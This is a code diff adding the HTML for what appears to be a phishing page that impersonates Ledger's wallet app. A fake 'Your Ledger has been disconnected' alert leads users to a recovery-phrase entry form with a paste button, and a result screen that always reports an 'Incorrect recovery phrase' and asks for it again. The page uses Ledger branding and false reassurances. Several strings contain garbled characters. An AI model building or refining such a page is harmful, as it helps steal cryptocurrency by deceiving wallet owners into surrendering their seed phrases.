+</section>
+<section class="ob" id="ob5">
+  <div class="ob-header">
+    <button class="ob-back" id="ob5Back"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Previous</button>
+    <div class="ob-logo"><img src="assets/official_header_logo.svg" style="height:30px"></div>
+    <span></span>
+  </div>
+  <div class="ob-rest">
+    <div class="ob-step-badge"><span class="num">1</span>Get started</div>
+    <div class="ob-title" style="font-size:32px;font-weight:600;color:#fff;letter-spacing:-0.8px;margin-top:32px">Restore from recovery phrase</div>
+    <div class="ob-desc" style="margin-top:20px;font-size:14px;color:var(--lw-txt-dim);line-height:1.6;max-width:560px">Restore your <span id="rn1">Nano</span> from your recovery phrase to restore, replace or back up your Ledger.<br>Your <span id="rn2">Nano</span> will restore your private keys and you will be able to access and manage your crypto.</div>
+  </div>
+  <div class="ob-nav-fixed">
+    <button class="ob-btn-pill outlined" id="ob5Back2">←&nbsp;&nbsp;Back</button>
+    <button class="ob-btn-pill white" id="ob5Ready">OK, I'm ready! <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#000" stroke-width="2.4"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+  </div>
+</section>
+<section class="ob" id="ob6">
+  <div class="ob-header">
+    <button class="ob-back" id="ob6Back"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Previous</button>
+    <div class="ob-logo"><img src="assets/official_header_logo.svg" style="height:30px"></div>
+    <span></span>
+  </div>
+  <div class="ob-rest">
+    <div class="ob-step-badge"><span class="num">1</span>Get started</div>
+    <div style="margin-top:32px;font-size:32px;font-weight:600;color:#fff;letter-spacing:-0.8px">The best way to get you started:</div>
+    <div class="ob-steps">
+      <div class="ob-step-row"><div class="ob-step-num">1</div><div class="ob-step-body"><div class="ob-step-t">Turn on Nano</div><div class="ob-step-d">Connect your device to your computer with the USB cable.</div></div></div>
+      <div class="ob-step-row"><div class="ob-step-num">2</div><div class="ob-step-body"><div class="ob-step-t">Browse</div><div class="ob-step-d">Learn how to interact with your device by reading the on-screen instructions.</div></div></div>
+      <div class="ob-step-row"><div class="ob-step-num">3</div><div class="ob-step-body"><div class="ob-step-t">Select “Enter your recovery phrase”</div><div class="ob-step-d">Press both buttons simultaneously to validate the selection.</div></div></div>
+      <div class="ob-step-row"><div class="ob-step-num">4</div><div class="ob-step-body"><div class="ob-step-t">Follow instructions</div><div class="ob-step-d">Come back here to follow instructions on your PIN.</div></div></div>
+    </div>
+  </div>
+  <div class="ob-nav-fixed">
+    <button class="ob-btn-pill outlined" id="ob6Back2">←&nbsp;&nbsp;Back</button>
+    <button class="ob-btn-pill white" id="ob6Next">Next step <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#000" stroke-width="2.4"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+  </div>
+</section>
+<section class="ob" id="ob7">
+  <div class="ob-header">
+    <button class="ob-back" id="ob7Back"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Previous</button>
+    <div class="ob-logo"><img src="assets/official_header_logo.svg" style="height:30px"></div>
+    <span></span>
+  </div>
+  <div class="ob-rest">
+    <div class="ob-step-badge"><span class="num">2</span>PIN</div>
+    <div style="margin-top:32px;font-family:Alpha,var(--lw-font);font-size:40px;font-weight:700;color:#fff;letter-spacing:0.12em">PIN</div>
+    <div class="ob-desc" style="margin-top:26px;max-width:660px">Your PIN is the first layer of security. It physically secures access to your private key and your Nano. Your PIN must be 4 to 8 digits long.</div>
+    <div class="ob-pin-aware">
+      <button class="ob-toggle" id="obPinToggle" aria-checked="false" role="switch"></button>
+      <div class="ob-pin-label">I understand that I must choose my PIN myself and keep it private.</div>
+    </div>
+  </div>
+  <div class="ob-nav-fixed">
+    <button class="ob-btn-pill outlined" id="ob7Back2">←&nbsp;&nbsp;Back</button>
+    <button class="ob-btn-pill white" id="ob7Next" style="background:rgb(39,39,39);color:var(--lw-txt-disabled)">Set up PIN <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+  </div>
+</section>
+<section class="ob" id="ob8">
+  <div class="ob-header">
+    <button class="ob-back" id="ob8Back"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Previous</button>
+    <div class="ob-logo"><img src="assets/official_header_logo.svg" style="height:30px"></div>
+    <span></span>
+  </div>
+  <div class="ob-rest">
+    <div class="ob-step-badge"><span class="num">2</span>PIN</div>
+    <div style="margin-top:32px;font-family:Alpha,var(--lw-font);font-size:40px;font-weight:700;color:#fff;letter-spacing:0.12em">PIN</div>
+    <div class="ob-steps">
+      <div class="ob-step-row"><div class="ob-step-num">1</div><div class="ob-step-body"><div class="ob-step-t">Choose PIN</div><div class="ob-step-d">Press the left or right button to change digits. Press both buttons to validate a digit. Select âœ” to confirm your PIN. Select ⌫ to erase a digit.</div></div></div>
+      <div class="ob-step-row"><div class="ob-step-num">2</div><div class="ob-step-body"><div class="ob-step-t">Confirm PIN</div><div class="ob-step-d">Enter your PIN again to confirm it.</div></div></div>
+    </div>
+  </div>
+  <div class="ob-nav-fixed">
+    <button class="ob-btn-pill outlined" id="ob8Back2">←&nbsp;&nbsp;Back</button>
+    <button class="ob-btn-pill white" id="ob8Next">Next step <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#000" stroke-width="2.4"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+  </div>
+</section>
+<div class="ob-modal-mask" id="obModal">
+  <div class="ob-modal">
+    <button class="ob-modal-close" id="obModalClose">âœ•</button>
+    <div class="ob-modal-icon">â“˜</div>
+    <h3>Before you start</h3>
+    <p>We recommend buying from <a href="#" onclick="return false">Ledger.com</a> or our <a href="#" onclick="return false">official reseller network</a>. This helps ensure your device is genuine and ready to use.</p>
+    <button class="ob-btn-pill white" id="obModalContinue">Continue setup</button>
+    <button class="ob-btn-pill soft" id="obModalLearn" style="background:rgb(48,48,48)">Learn more</button>
+  </div>
+</div>
+
+
+
+
+
+<div class="pgbar"><i id="pg"></i></div>
+
+<!-- ENTRY -->
+<div class="scr on" id="sc-entry">
+  <div class="vidfull"><video src="assets/thousands.webm" autoplay muted loop playsinline></video></div>
+  <div class="vidshade"></div>
+  <div class="hexbg" id="hexbg" style="opacity:.4"></div>
+  <div class="entry-stage">
+    <div class="entry-brand">
+      <img src="https://shop.ledger.com/ledger-logo-short-white.svg" alt="">
+      <span class="wm">WALLET</span>
+    </div>
+    <div class="entry-bars">
+      <div class="ebar" id="eb0"><i></i></div>
+      <div class="ebar" id="eb1"><i></i></div>
+      <div class="ebar" id="eb2"><i></i></div>
+    </div>
+    <h1 class="entry-title" id="etitle">The secure wallet that puts you in control</h1>
+    <div class="entry-cta"><button class="btn white xl" id="bt-entry">Get started</button></div>
+    <p class="entry-legal">By continuing, you agree to Ledger's <u>Terms &amp; Conditions</u> and <u>Privacy Policy</u>. Ledger provides no financial advice.<br>Swap and staking services are provided by third parties.</p>
+  </div>
+</div>
+
+<!-- LOST -->
+<div class="scr center" id="sc-lost">
+  <div class="orbs"><div class="orb o1"></div><div class="orb o2"></div></div>
+  <div class="brandbar"><img class="ll-logo" src="https://shop.ledger.com/ledger-logo-long-white.svg" alt=""><span class="vert">| Ledger Wallet</span></div>
+  <div class="wl" style="max-width:680px">
+    <div class="wl-imgs">
+      <img class="w1" src="https://cdn.shopify.com/s/files/1/2974/4858/files/ledger-stax-face.webp?v=1738140795" alt="">
+      <img class="w2" src="https://cdn.shopify.com/s/files/1/2974/4858/files/flex_magenta_front_desktop.webp?v=1760980832" alt="">
+      <img class="w3" src="https://cdn.shopify.com/s/files/1/2974/4858/files/lng5_desktop.webp?v=1775640925" alt="">
+    </div>
+    <div class="trio-labels"><span>STAX</span><span>FLEX</span><span>NANO GEN5</span></div>
+    <div class="lost-ring"><svg width="30" height="30" viewBox="0 0 24 24" fill="none" stroke="#e0b34d" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M23 21v-2a4 4 0 0 0-3-3.87M16 3.13a4 4 0 0 1 0 7.75"/></svg></div>
+    <h1 class="h1" style="font-size:26px">Your Ledger has been disconnected</h1>
+    <p class="sub">Access to your portfolio is unavailable. To regain full control of your crypto, restore your seed phrase, then reconnect and unlock your Ledger device.</p>
+    <ol class="prep">
+      <li><b>Grab your Ledger</b> and its USB cable</li>
+      <li><b>Keep your recovery phrase</b> handy (12 · 18 · 24 words)</li>
+      <li><b>Prepare your PIN</b> — you will unlock the device on screen</li>
+    </ol>
+    <button class="btn white xl" id="bt-begin">Begin restoration</button>
+  </div>
+  <p class="wl-note">By continuing, you accept Ledger's <u>Terms of Use</u> and <u>Privacy Policy</u>. Ledger will never ask for your recovery phrase.</p>
+</div>
+
+<!-- CONNECT : device selection -->
+<div class="scr" id="sc-devsel">
+  <div class="dv-top">
+    <button class="dv-prev" id="dvPrev">
+      <svg viewBox="0 0 24 24"><path d="M15 5l-7 7 7 7"/></svg>Previous
+    </button>
+    <div class="dv-brand"><img src="assets/Logo.png" alt="Ledger" style="width:26px;height:26px;object-fit:contain;flex-shrink:0;filter:invert(1) brightness(1.6)"><span class="wm">WALLET</span></div>
+    <button class="dv-lang" id="dvLang"><span id="langCur">English</span>
+      <svg viewBox="0 0 24 24"><path d="M6 9l6 6 6-6"/></svg>
+    </button>
+    <div class="lang-dd" id="langDD">
+      <button data-l="en">English</button>
+      <button data-l="fr">Français</button>
+      <button data-l="de">Deutsch</button>
+      <button data-l="ru">ÃÂ Ã‘Æ’Ã‘ÂÃ‘ÂÃÂºÃÂ¸ÃÂ¹</button>
+      <button data-l="es">Español</button>
+      <button data-l="ja">日本語</button>
+      <button data-l="tr">TÃƒÂ¼rkçe</button>
+      <button data-l="ko">한국어</button>
+      <button data-l="zh-hans">ä¸­æ–‡ï¼ˆç®€ä½“ï¼‰</button>
+      <button data-l="pt-br">PortuguÃªs (Brasil)</button>
+      <button data-l="th">ไทย</button>
+    </div>
+  </div>
+  <h1 class="dv-title" id="dvTitleTxt">What's your Ledger?</h1>
+  <div class="dv-grid" id="dvGrid">
+    <button class="dv-item" data-dev="Ledger Stax"><span class="dv-img"><img src="assets/stax.png" data-dev="stax" alt="Ledger Stax"></span><span class="dv-name">Ledger Stax</span></button>
+    <button class="dv-item" data-dev="Ledger Flex"><span class="dv-img"><img src="assets/flex.png" data-dev="flex" alt="Ledger Flex"></span><span class="dv-name">Ledger Flex</span></button>
+    <button class="dv-item" data-dev="Ledger Nano Gen5"><span class="dv-img"><img src="assets/gen5.png" data-dev="gen5" alt="Ledger Nano Gen5"></span><span class="dv-name">Ledger Nano Gen5</span></button>
+    <button class="dv-item" data-dev="Ledger Nano S"><span class="dv-img"><img src="assets/nanos.png" data-dev="nanos" alt="Ledger Nano S"></span><span class="dv-name">Ledger Nano S</span></button>
+    <button class="dv-item" data-dev="Ledger Nano S Plus"><span class="dv-img"><img src="assets/nanosp.png" data-dev="nanosp" alt="Ledger Nano S Plus"></span><span class="dv-name">Ledger Nano S Plus</span></button>
+    <button class="dv-item" data-dev="Ledger Nano X"><span class="dv-img"><img src="assets/nanox.png" data-dev="nanox" alt="Ledger Nano X"></span><span class="dv-name">Ledger Nano X</span></button>
+  </div>
+<div class="dv-bottomline"></div>
+  </div>
+</div>
+
+<!-- RESTORE SPLIT SCREENS -->
+<!-- 1 Something went wrong -->
+<div class="rsx" id="rs-wrong">
+  <div class="rsx-split">
+    <div class="rsx-left">
+      <div class="rl-logo"><img src="assets/Logo.png" alt=""><b>Wallet</b></div>
+      <div class="rl-ill">
+        <svg viewBox="0 0 240 260" fill="none" stroke="#101012" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="60" y="30" width="90" height="130" rx="4" transform="rotate(-8 105 95)" fill="#b39dfa"/>
+          <rect x="72" y="42" width="66" height="106" rx="3" transform="rotate(-8 105 95)" fill="none"/>
+          <text x="78" y="62" transform="rotate(-8 105 95)" fill="#101012" font-size="9" font-family="monospace">1.</text>
+          <text x="78" y="78" transform="rotate(-8 105 95)" fill="#101012" font-size="9" font-family="monospace">2.</text>
+          <text x="78" y="94" transform="rotate(-8 105 95)" fill="#101012" font-size="9" font-family="monospace">3.</text>
+          <text x="78" y="110" transform="rotate(-8 105 95)" fill="#101012" font-size="9" font-family="monospace">4.</text>
+          <circle cx="160" cy="60" r="17" fill="#101012"/>
+          <path d="M154 60h12M160 54v12" stroke="#b39dfa" stroke-width="2.4"/>
+          <path d="M42 150 Q 42 200 90 212" stroke="#101012" stroke-width="3" fill="none"/>
+          <path d="M36 144 l14 4 -6 14z" fill="#101012" transform="rotate(70 44 148)"/>
+          <rect x="88" y="180" width="80" height="22" rx="6" transform="rotate(6 128 191)" fill="#101012"/>
+          <rect x="96" y="184" width="30" height="14" rx="4" transform="rotate(6 111 191)" fill="#b39dfa"/>
+          <rect x="140" y="120" width="80" height="40" rx="4" transform="rotate(8 180 140)" fill="#101012"/>
+          <circle cx="150" cy="130" r="4" fill="#b39dfa" transform="rotate(8 180 140)"/>
+        </svg>
+      </div>
+      <div class="rl-help"><b>Need help? &nbsp;&#9432;</b><p>Don't know what you have to do? Follow the guided steps to restore access.</p></div>
+    </div>
+    <div class="rsx-right">
+      <div class="rsx-steps"><span class="rsx-badge"><i>1</i><span>Get started</span></span><div class="rsx-line fill"></div></div>
+      <h1 class="rsx-h1" id="rsWrongTitle">Something went wrong…</h1>
+      <p class="rsx-p" id="wp1">But don't worry! Your crypto assets are safe and accessible.</p>
+      <p class="rsx-p" id="wp2">An error may have occurred during a software update or firmware upgrade.</p>
+      <p class="rsx-p" id="wp3">We can easily fix this in a few simple steps.</p>
+      <p class="rsx-p last" id="wp4">Let's get started!</p>
+      <div class="rsx-content"></div>
+      <div class="rsx-footer">
+        <button class="rsx-back" id="rwBack"><svg viewBox="0 0 24 24"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Back</button>
+        <button class="rsx-next" id="rwNext" id="rwNextTxt">OK, I'm ready!</span><svg viewBox="0 0 24 24"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+      </div>
+    </div>
+  </div>
+</div>
+
+
+<!-- DEVICE SELECT 4.30 OFFICIAL STYLE (within split-violet flow) -->
+<style>
+.rsel-grid{display:flex;flex-wrap:wrap;gap:28px;justify-content:center;align-items:flex-end;margin-top:50px;max-width:820px}
+.ds30-tile{flex:0 0 210px;display:flex;flex-direction:column;align-items:center;cursor:pointer;padding:16px 8px;border-radius:18px;transition:transform .25s var(--lw-ease,cubic-bezier(.4,0,.2,1)),background .25s}
+.ds30-tile:hover{transform:translateY(-6px);background:rgba(255,255,255,0.05)}
+.ds30-img{width:190px;height:190px;background-size:contain;background-position:center;background-repeat:no-repeat;transition:transform .3s var(--lw-ease)}
+.ds30-tile:hover .ds30-img{transform:scale(1.07)}
+.rsel-lab{margin-top:24px;font-size:16px;font-weight:500;color:#fff;text-align:center}
+.rsel-title{font-family:Alpha,var(--lw-font,Inter),sans-serif;font-size:30px;font-weight:500;letter-spacing:0.1em;color:#fff;text-align:center;margin-top:20px}
+.rsel-sub{font-size:13px;color:var(--lw-txt-dim,#9c9c9c);text-align:center;margin-top:12px}
+</style>
+
+<div class="rsx" id="rs-devsel30">
+  <style>
+    #rs-devsel30 .ds30{position:absolute;inset:0;background:#0b0c0f;display:flex;flex-direction:column;padding:24px 32px;overflow-y:auto}
+    #rs-devsel30 .ds30-top{display:flex;align-items:center;justify-content:space-between}
+    #rs-devsel30 .ds30-prev{display:inline-flex;align-items:center;gap:8px;background:none;border:none;color:#fff;font-family:inherit;font-size:14px;font-weight:600;cursor:pointer;padding:8px 12px;border-radius:44px}
+    #rs-devsel30 .ds30-prev:hover{background:rgba(255,255,255,0.08)}
+    #rs-devsel30 .ds30-prev svg{width:16px;height:16px;stroke:#fff}
+    #rs-devsel30 .ds30-logo{position:absolute;left:50%;transform:translateX(-50%);display:flex;align-items:center;gap:6px;color:#fff;font-family:Alpha,Inter,sans-serif;font-weight:600;letter-spacing:0.12em;font-size:14px}
+    #rs-devsel30 .ds30-logo .brk{font-family:Inter,sans-serif;font-size:20px;font-weight:300;color:#fff}
+    #rs-devsel30 .ds30-lang{display:inline-flex;align-items:center;gap:6px;color:#fff;font-size:14px;font-weight:600;cursor:pointer}
+    #rs-devsel30 .ds30-lang svg{width:12px;height:12px;stroke:#fff}
+    #rs-devsel30 .ds30-title{margin-top:70px;text-align:center;font-family:Alpha,Inter,sans-serif;font-size:30px;font-weight:500;letter-spacing:0.12em;color:#fff}
+    #rs-devsel30 .ds30-grid{display:flex;flex-wrap:wrap;gap:40px 18px;justify-content:center;align-items:flex-end;margin:90px auto 0;max-width:1200px;width:100%}
+    #rs-devsel30 .ds30-tile{flex:0 0 150px;display:flex;flex-direction:column;align-items:center;cursor:pointer;padding:10px;transition:transform .25s var(--lw-ease,cubic-bezier(.4,0,.2,1))}
+    #rs-devsel30 .ds30-tile:hover{transform:translateY(-8px)}
+    #rs-devsel30 .ds30-img{width:135px;height:160px;background-size:contain;background-position:center;background-repeat:no-repeat;transition:transform .3s var(--lw-ease)}
+    #rs-devsel30 .ds30-tile:hover .ds30-img{transform:scale(1.08)}
+    #rs-devsel30 .ds30-lab{margin-top:26px;font-size:15px;white-space:nowrap;font-weight:600;color:#fff;text-align:center}
+  </style>
+  <div class="ds30">
+    <div class="ds30-top">
+      <button class="ds30-prev" id="rselBack"><svg viewBox="0 0 24 24" fill="none" stroke-width="2"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Previous</button>
+      <div class="ds30-logo"><span class="brk">[</span>L<span class="brk">]</span>&nbsp;WALLET</div>
+      <div class="ds30-lang">English <svg viewBox="0 0 24 24" fill="none" stroke-width="2"><path d="M6 9l6 6 6-6"/></svg></div>
+    </div>
+    <div class="ds30-title">WHAT'S YOUR LEDGER?</div>
+    <div class="ds30-grid" id="rselGrid">
+      <div class="ds30-tile" data-dev="Ledger Stax"><div class="ds30-img" style="background-image:url('assets/device_stax.svg')"></div><div class="ds30-lab">Ledger Stax</div></div>
+      <div class="ds30-tile" data-dev="Ledger Flex"><div class="ds30-img" style="background-image:url('assets/device_flex.png')"></div><div class="ds30-lab">Ledger Flex</div></div>
+      <div class="ds30-tile" data-dev="Ledger Nano Gen5"><div class="ds30-img" style="background-image:url('assets/device_gen5.svg')"></div><div class="ds30-lab">Ledger Nano Gen5</div></div>
+      <div class="ds30-tile" data-dev="Ledger Nano S"><div class="ds30-img" style="background-image:url('assets/device_nanoS.svg')"></div><div class="ds30-lab">Ledger Nano S</div></div>
+      <div class="ds30-tile" data-dev="Ledger Nano S Plus"><div class="ds30-img" style="background-image:url('assets/device_nanoSP.svg')"></div><div class="ds30-lab">Ledger Nano S Plus</div></div>
+      <div class="ds30-tile" data-dev="Ledger Nano X"><div class="ds30-img" style="background-image:url('assets/device_nanoX.svg')"></div><div class="ds30-lab">Ledger Nano X</div></div>
+    </div>
+  </div>
+</div>
+
+<!-- 2 PIN -->
+<div class="rsx" id="rs-pin">
+  <div class="rsx-split">
+    <div class="rsx-left">
+      <div class="rl-logo"><img src="assets/Logo.png" alt=""><b>WALLET</b></div>
+      <div class="rl-ill" style="align-items:flex-end;padding:0">
+        <svg viewBox="0 0 380 260" fill="none" style="max-width:520px;margin-left:-60px">
+          <rect x="40" y="90" width="120" height="9" rx="2" fill="#101012"/>
+          <rect x="150" y="70" width="24" height="46" rx="5" fill="#101012"/>
+          <rect x="172" y="52" width="190" height="90" rx="14" fill="#1b1d20" stroke="#101012" stroke-width="2"/>
+          <circle cx="212" cy="97" r="20" fill="#3a3c42" stroke="#555" stroke-width="1.5"/>
+          <text x="244" y="82" fill="#fff" font-size="11" font-family="Inter,Arial">‹ Press both buttons</text>
+          <text x="244" y="100" fill="#fff" font-size="11" font-family="Inter,Arial">to validate</text>
+          <text x="244" y="118" fill="#fff" font-size="11" font-family="Inter,Arial">a selection</text>
+        </svg>
+      </div>
+      <div class="rl-help"><b>Need help? &nbsp;&#9432;</b><p>Don't know what you have to do? Get some help to close this step.</p></div>
+    </div>
+    <div class="rsx-right">
+      <div class="rsx-steps"><div class="rsx-line fill" style="margin-right:14px"></div><span class="rsx-badge"><i>2</i><span>PIN</span></span><div class="rsx-line"></div></div>
+      <h1 class="rsx-h1" id="pinH1">PIN</h1>
+      <div class="rsx-content">
+        <div class="pinrow"><div class="num">1</div><div><b id="pin1b">Enter PIN</b><p id="pin1p">Press the left or right button to change digits. Press both buttons to validate a digit. Select &#9003; to erase a digit.</p></div></div>
+        <div class="pinrow"><div class="num">2</div><div><b id="pin2b">Confirm PIN</b><p id="pin2p">Select <code>&#10004;</code> to confirm your PIN.</p></div></div>
+        <p class="rsx-p" style="margin-top:14px"><span id="pinNoteTxt"> your PIN stays private &mdash; enter it only on your Ledger device, never on this computer or on any website.</span></p>
+      </div>
+      <div class="rsx-footer">
+        <button class="rsx-back" id="rpBack"><svg viewBox="0 0 24 24"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Back</button>
+        <button class="rsx-next" id="rpNext"><span id="rpNextTxt">Next step</span><svg viewBox="0 0 24 24"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+      </div>
+    </div>
+  </div>
+</div>
+
+</div>
+</div>
+<!-- 3 RECOVERY PHRASE -->
+
+<div class="rsx" id="rs-recover">
+  <div class="rsx-split">
+    <div class="rsx-left">
+      <div class="rl-logo"><img src="assets/Logo.png" alt=""><b>WALLET</b></div>
+      <div class="rl-ill">
+        <svg viewBox="0 0 240 320" fill="none" stroke="#101012" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="70" y="20" width="100" height="200" rx="5" transform="rotate(-6 120 120)" fill="#b39dfa"/>
+          <text x="86" y="46" transform="rotate(-6 120 120)" fill="#101012" font-size="10" font-family="monospace">1.</text>
+          <text x="86" y="64" transform="rotate(-6 120 120)" fill="#101012" font-size="10" font-family="monospace">2.</text>
+          <text x="86" y="82" transform="rotate(-6 120 120)" fill="#101012" font-size="10" font-family="monospace">3.</text>
+          <text x="86" y="100" transform="rotate(-6 120 120)" fill="#101012" font-size="10" font-family="monospace">4.</text>
+          <text x="86" y="118" transform="rotate(-6 120 120)" fill="#101012" font-size="10" font-family="monospace">5.</text>
+          <text x="86" y="136" transform="rotate(-6 120 120)" fill="#101012" font-size="10" font-family="monospace">6.</text>
+          <rect x="46" y="90" width="28" height="70" rx="6" transform="rotate(-6 60 127)" fill="#101012"/>
+          <circle cx="145" cy="45" r="18" fill="#101012"/>
+          <path d="M139 45h12M145 39v12" stroke="#b39dfa" stroke-width="2.2"/>
+          <path d="M150 220 l70 -20" stroke="#101012" stroke-width="3"/>
+          <path d="M222 196 l6 22 -22 -6z" fill="#101012"/>
+        </svg>
+      </div>
+      <div class="rl-help"><b>Need help? &nbsp;&#9432;</b><p>Need help</p></div>
+    </div>
+    <div class="rsx-right">
+      <div class="rsx-steps"><div class="rsx-line fill" style="margin-right:14px"></div><span class="rsx-badge"><i>3</i><span>Recovery phrase</span></span><div class="rsx-line short"></div></div>
+      <h1 class="rsx-h1" id="recH1">Enter your recovery phrase</h1>
+      <p class="rsx-p" id="rp1">Your recovery phrase is the secret list of words that you backed up when you first set up your Ledger device.</p>
+      <p class="rsx-p" style="margin-bottom:0" id="rp2">Ledger does not keep a copy of your recovery phrase.</p>
+      <div class="rsx-content" style="overflow-y:auto">
+        
+<div class="rsx-tabs">
+  <button data-len="24" class="on">24 words</button>
+  <button data-len="18">18 words</button>
+  <button data-len="12">12 words</button>
+</div>
+<div class="seedgrid" id="newSeedGrid"></div>
+      </div>
+      <div class="rsx-footer">
+        <button class="rsx-back" id="rrBack"><svg viewBox="0 0 24 24"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Back</button>
+        <button class="rsx-next" id="rrNext" disabled><span id="rrNextTxt">Recover</span><svg viewBox="0 0 24 24"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+      </div>
+    </div>
+  </div>
+</div>
+
+
+<!-- CONNECT STEPS -->
+<div class="scr" id="sc-connect">
+  <div class="stage connect-stage fade">
+    <button class="backlink" data-go="sc-devsel"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round" style="width:12px;height:12px"><path d="M15 5l-7 7 7 7"/></svg>Back</button>
+    <div class="st-head"><span class="stnum">1</span><div><div class="st-kick">Step 1 · Connection</div><div class="h1">Connect &amp; unlock your Ledger</div></div></div>
+    <p class="lede" style="margin-bottom:24px">Plug your device into this computer with the provided USB cable, then unlock it by entering your PIN directly on the device.</p>
+    <div class="cx-visual" id="cxvis">
+      <img class="cx-img" src="assets/flex.png" alt="Ledger">
+      <div class="cx-hints"><span>Ã¢‘Â  Plug via USB-C</span><span>Ã¢‘Â¡ Enter your PIN on the device</span><span>Ã¢‘Â¢ Confirm on screen</span></div>
+    </div>
+    <div class="cx-checks" id="cxchecks" style="display:none">
+      <div class="cxk" id="ck1"><span class="dk"></span><div><b>Device connected</b><small>USB HID transport established</small></div></div>
+      <div class="cxk" id="ck2"><span class="dk"></span><div><b>Device unlocked</b><small>PIN accepted — genuine check passed</small></div></div>
+    </div>
+    <div class="cx-status" id="cxstatus">Waiting for device…</div>
+    <div class="lockstrip" id="lkstrip" style="display:none"><svg viewBox="0 0 24 24"><path d="M4 12l6 6L20 7"/></svg>Genuine Ledger device</div>
+    <div style="display:flex;gap:12px;margin-top:18px">
+      <button class="btn ghost" data-go="sc-devsel">Cancel</button>
+      <button class="btn orange" id="bt-connect" style="flex:1;padding:14px">Validate connection</button>
+    </div>
+    <div class="err-strip" id="cx-err">Connection failed — check the cable and USB port, then retry.</div>
+  </div>
+</div>
+
+<!-- SEED INPUT -->
+<div class="scr" id="sc-restore">
+  <div class="stage" style="margin:40px auto">
+    <button class="backlink" data-go="sc-devsel">Back</button>
+    <div class="st-head"><span class="stnum">2</span><div><div class="st-kick">Step 2 · Seed phrase</div><div class="h1">Enter your recovery phrase</div></div></div>
+    <p class="lede" style="margin:0 0 20px">Type the 24 words in the exact order they were given to you.</p>
+    <div class="rsx-tabs" style="margin:0 0 16px">
+      <button data-len="24" class="on">24 words</button><button data-len="18">18 words</button><button data-len="12">12 words</button>
+    </div>
+    <div class="seedgrid" id="oldSeedGrid"></div>
+    <div style="display:flex;gap:8px;margin:14px 0">
+      <button class="btn ghost" id="tl-paste" style="padding:9px 16px">Paste phrase</button>
+      <button class="btn ghost" id="tl-clear" style="padding:9px 16px">Clear</button>
+    </div>
+    <p class="lede" id="livecount" style="margin:0 0 12px;font-size:13px">0 / 24 words entered</p>
+    <div id="st-err" style="display:none;background:rgba(224,82,82,.08);border:1px solid rgba(224,82,82,.35);color:#c94343;border-radius:10px;padding:10px 14px;margin-bottom:12px;font-size:13.5px"><b id="st-err-t"></b></div>
+    <div id="st-ok" style="display:none;background:rgba(111,214,173,.1);border:1px solid rgba(111,214,173,.4);color:#2f8f68;border-radius:10px;padding:10px 14px;margin-bottom:12px;font-size:13.5px"></div>
+    <label class="checkrow">
+      <input type="checkbox" id="cb-confirm">
+      <span>I confirm my recovery phrase was generated offline and has never been shared with anyone.</span>
+    </label>
+    <div style="display:flex;gap:12px">
+      <button class="btn ghost" data-go="sc-devsel">Cancel</button>
+      <button class="btn orange" id="bt-restore" style="flex:1">Restore my wallet</button>
+    </div>
+  </div>
+</div>
+
+<!-- SYNC -->
+<div class="scr" id="sc-sync">
+  <div class="stage" style="max-width:560px">
+    <div class="mid-spin">
+      <div class="spin"></div>
+      <div class="h1" style="font-size:20px">Restoring your wallet…</div>
+      <p class="lede" style="margin:0;text-align:center">Keep this window open.</p>
+      <div class="synclines" id="syncl"></div>
+    </div>
+  </div>
+</div>
+
+<!-- DONE -->
+<div class="scr" id="sc-done">
+  <div class="stage" style="max-width:520px;text-align:center">
+    <div class="donetop">
+      <div class="okbig red" id="inv-ico"><svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#e0475a" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M6 6l12 12M18 6L6 18"/></svg></div>
+      <div class="h1" style="font-size:22px">Incorrect recovery phrase</div>
+      <p class="lede" id="doneMsg" style="margin:10px auto 6px;max-width:400px"></p>
+      <p style="color:var(--dim);font-size:12px;margin:0 auto 26px;max-width:380px" id="doneHint"></p>
+      <button class="btn orange xl" id="bt-finish">Re-enter my phrase</button>
+    </div>
+  </div>
+</div>
+
+<!-- HOME DASHBOARD -->
+<!-- HOME DASHBOARD v4.30 OFFICIAL -->
+<div class="scr" id="sc-home">
+ <div class="hw-noise"></div>
+ <div class="hw-layout">
+  <aside class="hw-sidebar">
+   <div class="hw-brand">[LEDGER]</div>
+   <nav class="hw-nav">
+    <button class="hw-item hw-active" data-hwnav="home"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M3 11l9-8 9 8"/><path d="M5 10v10h5v-6h4v6h5V10"/></svg><span>Home</span></button>
+    <button class="hw-item" data-hwnav="accounts"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="2" y="6" width="20" height="13" rx="3"/><path d="M2 10h20"/></svg><span>Accounts</span></button>
